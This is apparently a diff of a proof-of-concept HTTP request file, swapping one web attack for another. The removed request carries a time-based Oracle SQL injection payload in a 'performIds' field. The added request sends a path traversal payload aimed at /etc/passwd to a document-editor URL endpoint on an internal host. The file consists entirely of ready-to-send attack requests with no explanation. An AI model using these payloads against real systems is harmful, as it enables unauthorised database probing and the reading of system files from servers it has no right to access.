@@ -1,8 +1,15 @@
-
-POST /voffice/action/missionAction/getFieldIdFromOrgPerform HTTP/1.1
-Host: TARGET
-Content-Type: application/x-www-form-urlencoded
-Authorization: Bearer <JWT_TOKEN>
-Cookie: JSESSIONID=<SESSION_ID>
-
-data={"performIds":"1) UNION SELECT 1 FROM DUAL WHERE 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)--"}&isSecurity=
+POST /ServiceMobile_V02/resources/wopi/generate-online-editor-url HTTP/1.1
+Host: 10.30.132.82:8900
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:151.0) Gecko/20100101 Firefox/151.0
+Accept: application/json, text/plain, */*
+Accept-Language: vi
+Accept-Encoding: gzip, deflate, br
+Referer: http://10.30.132.82:8900/text/electronic-signature-system/text-promulgate
+Content-Type: application/json
+Authorization: Bearer <JWT>
+Access-Control-Allow-Origin: *
+Content-Length: 115
+Origin: http://10.30.132.82:8900
+Connection: keep-alive
+{"filePath":"../../../../../../../../etc/passwd","fileName":"x","storage":"storage_4","local":true,"canEdit":
+false}
